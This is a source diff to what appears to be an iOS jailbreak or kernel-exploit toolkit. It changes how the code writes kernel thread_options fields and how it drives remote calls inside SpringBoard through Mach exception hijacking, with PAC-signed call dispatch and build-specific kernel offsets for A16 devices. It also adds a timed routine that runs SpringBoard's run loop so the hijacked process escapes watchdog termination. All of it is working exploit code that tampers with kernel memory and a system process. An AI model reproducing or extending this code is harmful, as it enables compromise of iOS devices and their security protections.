@@ -16,6 +16,7 @@
 #import <stdatomic.h>
 #import <sys/proc.h>
 #import <sys/sysctl.h>
+#import <time.h>
 #import <unistd.h>
 
 static NSString *const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
@@ -40,6 +41,32 @@ enum {
 /* Exact 24A94425 stack layout for Cyanide's blocked TRO helper. */
 static const uint64_t kDuoTROStackSlotFromKernelSP = 0x128;
 static const uint64_t kDuoTROMaskFromKernelSP = 0x138;
+
+/*
+ * A16 / 24A446 per-reply thread_options lane counter.  The low 16 bits hold
+ * the real options (including TH_IN_MACH_EXCEPTION), bytes +0xcc..+0xcf are
+ * the validated scratch/padding lane used by the unsigned-max carrier.  The
+ * top 16 bits of the high dword are incremented every reply so the full
+ * qword monotonically increases and one max store can both clear the
+ * exception bit and restore the low options.  No zero+bootstrap pair is
+ * needed per RemoteCall.
+ */
+static uint32_t gRCA16OptionsLane = 1;
+
+/*
+ * SpringBoard's main thread misses its watchdog check-in if held in Mach
+ * exception delivery for 60 seconds.  On A16 a RemoteCall round trip is slow
+ * enough that an animation batch exceeds that window, so every 20 seconds of
+ * held time run SpringBoard's main CFRunLoop as a remote call for 4 seconds
+ * to service watchdogd/pending UI work, then return to the 0x401 sentinel.
+ */
+static BOOL gRCA16CheckinEnabled;
+static BOOL gRCA16CheckinInProgress;
+static uint64_t gRCA16DifftimeFn;
+static uint64_t gRCA16RunLoopFn;
+static uint64_t gRCA16RunLoopMode;
+static uint64_t gRCA16CheckinHeldStartNs;
+static unsigned gRCA16CheckinCount;
 
 typedef struct {
     uint64_t x[29];
@@ -1171,30 +1198,32 @@ static BOOL RCPrepareCrossProcessExceptionReply(
         return NO;
     }
     if (o->a16_39bit) {
-        // A16/H15G: exact-zero the options qword, then restore the low options
-        // with a nonzero high lane (max carrier ordering).  The target is
-        // parked in exception delivery, so the transient scheduling bits in
-        // the qword are disposable, matching the validated A16 flow.
-        uint16_t desiredOptions =
-            (uint16_t)((uint32_t)originalOptions & 0xffffU) &
-            (uint16_t)~RCThreadInMachException;
+        // A16/H15G: keep the low options (minus TH_IN_MACH_EXCEPTION) and
+        // increment the scratch lane in the high dword so one monotonic max
+        // store both clears the exception bit and restores the options.  This
+        // replaces the old exact-zero + max pair that cost two ANE loads on
+        // every RemoteCall.
+        uint32_t lane = gRCA16OptionsLane++;
+        if (lane == 0) lane = gRCA16OptionsLane++;
+        uint64_t laneWord =
+            (uint64_t)(UINT32_C(0x00000001) |
+                       ((lane & UINT32_C(0xffff)) << 16)) << 32;
         uint64_t desired =
-            (UINT64_C(1) << 32) | (uint64_t)desiredOptions;
-        if (!RCWrite64(kernelThread + o->thread_options, 0, error,
-                       [phase stringByAppendingString:
-                           @" TH_IN_MACH_EXCEPTION zero"]) ||
-            !RCWriteMonotonicMax64(kernelThread + o->thread_options,
-                                   desired, error,
+            laneWord | (uint64_t)(originalOptions & 0x7fffULL);
+        NSError *writeError = nil;
+        if (!RCWriteMonotonicMax64(kernelThread + o->thread_options,
+                                   desired, &writeError,
                                    [phase stringByAppendingString:
-                                       @" TH_IN_MACH_EXCEPTION restore"]) ||
+                                       @" TH_IN_MACH_EXCEPTION max-options"]) ||
             !RCQuiesceTransport(180000, logger, error,
                                 [@"state-reply-" stringByAppendingString:
                                     phase])) {
+            if (error && !*error) *error = writeError;
             return NO;
         }
         RCLog(logger,
-            @"RC DUO STATE_REPLY phase=%@ policy=a16-zero-max-options options=0x%016llx",
-            phase, desired);
+            @"RC DUO STATE_REPLY phase=%@ policy=a16-single-max-options options=0x%016llx lane=%u",
+            phase, desired, lane & 0xffffU);
         return YES;
     }
     if (!RCWrite64(kernelThread + o->thread_options, originalOptions,
@@ -2377,6 +2406,39 @@ static BOOL RCDuoRemoteDispatch(
         return NO;
     }
     if (result) *result = next.state.x[0];
+
+    if (gRCA16CheckinEnabled && !gRCA16CheckinInProgress &&
+        RCLayoutIsA16_39Bit()) {
+        uint64_t now = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+        if (gRCA16CheckinHeldStartNs == 0) gRCA16CheckinHeldStartNs = now;
+        const uint64_t budgetNs = UINT64_C(20) * UINT64_C(1000000000);
+        if (now >= gRCA16CheckinHeldStartNs &&
+            now - gRCA16CheckinHeldStartNs >= budgetNs) {
+            gRCA16CheckinInProgress = YES;
+            uint64_t durationArgs[2] = {4, 0};
+            BOOL ok = RCDuoRemoteDispatch(
+                signer, targetThread, targetOriginalOptions, exceptionPort,
+                pending, pendingActive, gRCA16DifftimeFn, durationArgs, 2,
+                NULL, 0, NULL, logger, error, @"a16-checkin-duration");
+            uint64_t reason = 0;
+            if (ok) {
+                uint64_t runArgs[2] = {gRCA16RunLoopMode, 0};
+                ok = RCDuoRemoteDispatch(
+                    signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, gRCA16RunLoopFn,
+                    runArgs, 2, NULL, 0, &reason, logger, error,
+                    @"a16-checkin-runloop");
+            }
+            gRCA16CheckinInProgress = NO;
+            if (!ok) return NO;
+            ++gRCA16CheckinCount;
+            gRCA16CheckinHeldStartNs =
+                clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+            RCLog(logger,
+                @"RC DUO A16_CHECKIN PASS count=%u runloop_s=4 reason=0x%llx next_in_ms=20000",
+                gRCA16CheckinCount, reason);
+        }
+    }
     return YES;
 }
 
@@ -2877,6 +2939,14 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     BOOL targetParked = NO;
     BOOL postTargetQuiesced = NO;
     BOOL targetNoPtrauthEnabled = NO;
+    gRCA16OptionsLane = 1;
+    gRCA16CheckinEnabled = NO;
+    gRCA16CheckinInProgress = NO;
+    gRCA16DifftimeFn = 0;
+    gRCA16RunLoopFn = 0;
+    gRCA16RunLoopMode = 0;
+    gRCA16CheckinHeldStartNs = 0;
+    gRCA16CheckinCount = 0;
     RCDuoPACSigner pacSigner;
     RCInitializePACSigner(&pacSigner);
     RCDuoExceptionMessage firstException = {0};
@@ -3032,6 +3102,11 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                   &targetOriginalMachineFlagsWord, &operationError,
                   @"target original machine flags")) {
         goto cleanup;
+    }
+    if (a16Layout) {
+        uint32_t previousLane = (uint32_t)(targetOriginalOptions >> 48);
+        gRCA16OptionsLane = previousLane + 1;
+        if (gRCA16OptionsLane == 0) gRCA16OptionsLane = 1;
     }
     if (!a16Layout) {
         if (!RCRead64(targetThread + o->thread_rop_pid, &targetRopKey,
@@ -3238,6 +3313,35 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
           a16Layout ? @"A16 no-ptrauth" : @"PAC cooperative",
           pacSigner.kernelThread, selfSharedCacheSlide,
           targetSharedCacheSlide, targetGetpid);
+    if (a16Layout) {
+        void *difftimeSymbol = dlsym(RTLD_DEFAULT, "difftime");
+        void *runLoopSymbol = dlsym(RTLD_DEFAULT, "CFRunLoopRunInMode");
+        if (!runLoopSymbol) {
+            dlopen("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation",
+                   RTLD_NOW);
+            runLoopSymbol = dlsym(RTLD_DEFAULT, "CFRunLoopRunInMode");
+        }
+        void *modeSymbol = dlsym(RTLD_DEFAULT, "kCFRunLoopDefaultMode");
+        uint64_t mode = modeSymbol ? *(uint64_t *)modeSymbol : 0;
+        uint64_t targetMode = 0;
+        if (!difftimeSymbol || !runLoopSymbol || !mode ||
+            !RCDuoTranslateSharedCacheAddress(
+                &pacSigner, mode, NO, &targetMode, &operationError,
+                @"kCFRunLoopDefaultMode")) {
+            if (!operationError) operationError = RCError(190,
+                @"A16 watchdog check-in run-loop targets were unavailable");
+            goto cleanup;
+        }
+        gRCA16DifftimeFn = (uint64_t)(uintptr_t)difftimeSymbol;
+        gRCA16RunLoopFn = (uint64_t)(uintptr_t)runLoopSymbol;
+        gRCA16RunLoopMode = targetMode;
+        gRCA16CheckinEnabled = YES;
+        gRCA16CheckinHeldStartNs =
+            clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+        RCLog(logger,
+              @"RC DUO A16_CHECKIN prepared budget_s=20 run_s=4 mode=0x%016llx",
+              targetMode);
+    }
     if (!a16Layout &&
         [NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
@@ -3405,22 +3509,6 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         goto cleanup;
     }
 
-    /* A16 / 24A446 uses the composed exact-write path, whose
-     * write64ExactAtAddress sleeps 1200 ms per store (zeroMapCount == 2).
-     * The setup phase has to close its bulk read session before the TRO
-     * dance, but once the target thread is parked in its first exception the
-     * session can be opened again. Every exception reply then clears
-     * thread_options through krw_kwrite64_observed instead of paying the
-     * exact-write delay on every RemoteCall; otherwise the animation-settings
-     * sequence is far longer than SpringBoard's watchdog window. */
-    if (a16Layout) {
-        if (!RCReadSessionBegin(&operationError,
-                                @"remote-call animation")) goto cleanup;
-        readSessionOpen = YES;
-        RCLog(logger,
-              @"RC DUO BULK_SESSION opened=1 purpose=animation-settings target=iPhone15,4");
-    }
-
     RCDuoThreadState callState = firstException.state;
     uint64_t signedPC = 0, signedLR = 0;
     BOOL noPtrauthDispatch = a16Layout ||
@@ -3549,12 +3637,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         goto cleanup;
     }
     RCLog(logger, @"RC DUO RESTORE verified=1 repeat_exception=0");
-
-    if (readSessionOpen) {
-        if (!RCReadSessionEnd(&operationError,
-                              @"remote-call animation")) goto cleanup;
-        readSessionOpen = NO;
-    }
+    gRCA16CheckinEnabled = NO;
 
     // All objects targeted by delayed models (dummy and PAC helpers included)
     // remain alive until this drain completes.  SpringBoard is already running
@@ -3593,6 +3676,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     success = YES;
 
 cleanup:
+    gRCA16CheckinEnabled = NO;
     if (readSessionOpen) {
         NSError *sessionError = nil;
         if (RCReadSessionEnd(&sessionError,
